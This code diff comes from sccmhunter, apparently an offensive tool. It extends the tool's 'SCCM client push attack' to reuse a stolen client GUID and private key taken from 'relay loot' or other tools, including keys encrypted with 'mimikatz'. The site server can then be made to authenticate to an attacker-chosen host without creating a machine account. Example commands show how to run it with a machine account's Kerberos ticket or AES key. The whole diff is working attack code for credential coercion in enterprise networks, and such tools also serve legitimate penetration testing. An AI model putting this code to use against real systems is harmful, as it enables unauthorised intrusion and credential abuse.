@@ -23,7 +23,8 @@ class HTTP:
                     dc_ip=None,ldaps=False, channel_binding=False, signing=False, kerberos=False, no_pass=False, hashes=None,
                     aes=None, debug=False, auto=False, computer_pass=None, computer_hash=None,computer_name=None,
                     computer_kerberos=False, computer_aes=None,
-                    uuid=None, mp=None, sp=False, spcn=None, sppid=None, spanon=False, altauth=False, sleep=None, logs_dir=None):
+                    uuid=None, mp=None, sp=False, spcn=None, sppid=None, spanon=False, altauth=False,
+                    reuse_key=None, reuse_guid=None, from_device=None, sleep=None, logs_dir=None):
         self.username = username
         self.password = password
         self.domain = domain
@@ -52,6 +53,9 @@ class HTTP:
         self.sppid = sppid
         self.spanon = spanon
         self.altauth =altauth
+        self.reuse_key = reuse_key
+        self.reuse_guid = reuse_guid
+        self.from_device = from_device
         self.sleep = int(sleep)
         self.targets = []
         self.logs_dir = logs_dir
@@ -128,10 +132,57 @@ class HTTP:
 # D. with a machine account authenticated over Kerberos (required since NTLM is rejected on the MP in SCCM 2509, or when the machine account is denied network NTLM logon):
 #       KRB5CCNAME=/tmp/<machine>.ccache python3 sccmhunter.py http -mp <target> -cn '<machine>$' -ck -no-pass -dc-ip <DC_IP> -d <DOMAIN>
 #       (or request the ticket in-line: python3 sccmhunter.py http -mp <target> -cn '<machine>$' -ck -caes <aes_key> -dc-ip <DC_IP> -d <DOMAIN>)
+    def _load_reuse_identity(self):
+        """Load an already-registered client identity (GUID + private key) from
+        an arbitrary location, so the push can be triggered without creating a
+        machine account (no MAQ, no AD write). Accepts either an explicit
+        --reuse-key/--reuse-guid pair or a --from-device directory holding
+        key.pem + guid.txt (sccmhunter, SCCMSecrets and relay loot all match).
+        Returns (guid, key) or (None, None) when no reuse was requested."""
+        key_path = self.reuse_key
+        guid = self.reuse_guid
+        if self.from_device:
+            d = self.from_device.rstrip("/")
+            key_path = key_path or f"{d}/key.pem"
+            if not guid:
+                try:
+                    with open(f"{d}/guid.txt") as f:
+                        guid = f.read().strip()
+                except FileNotFoundError:
+                    logger.info(f"[-] {d}/guid.txt not found.")
+                    sys.exit(1)
+        if not key_path:
+            return None, None
+        if not guid:
+            logger.info("[-] Client reuse requires a GUID (-rg/--reuse-guid, or a guid.txt in --from-device).")
+            sys.exit(1)
+        try:
+            with open(key_path, "rb") as f:
+                data = f.read()
+        except FileNotFoundError:
+            logger.info(f"[-] Private key not found: {key_path}")
+            sys.exit(1)
+        # SCCMSecrets writes the key unencrypted; sccmhunter encrypts with 'mimikatz'.
+        for pw in (None, b"mimikatz"):
+            try:
+                return guid, serialization.load_pem_private_key(data, password=pw)
+            except (ValueError, TypeError):
+                continue
+        logger.info(f"[-] Could not load private key {key_path} (tried plaintext and 'mimikatz').")
+        sys.exit(1)
+
     def sccm_push(self):
         logger.info(f"[*] Performing SCCM client push attack")
         key = None
-        if self.uuid:
+        reuse_guid, reuse_key = self._load_reuse_identity()
+        if reuse_key:
+            if not self.spcn:
+                logger.info("[-] Client Name (-spcn) required: the IP/FQDN the site server should authenticate to.")
+                sys.exit(1)
+            key = reuse_key
+            self.uuid = reuse_guid
+            logger.info(f"[+] Reusing already-registered client GUID {reuse_guid} (no machine account, no MAQ).")
+        elif self.uuid:
             logger.info(f"Detected uuid, trying to reuse alreday created client with uuid: {self.uuid}, \n[!] probably wont work since client needs to be not installed to trigger sccm push... ")
             with open (f"{self.logs_dir}/{self.uuid}.pem", "rb") as g:
                 key = serialization.load_pem_private_key(g.read(), password=b"mimikatz")
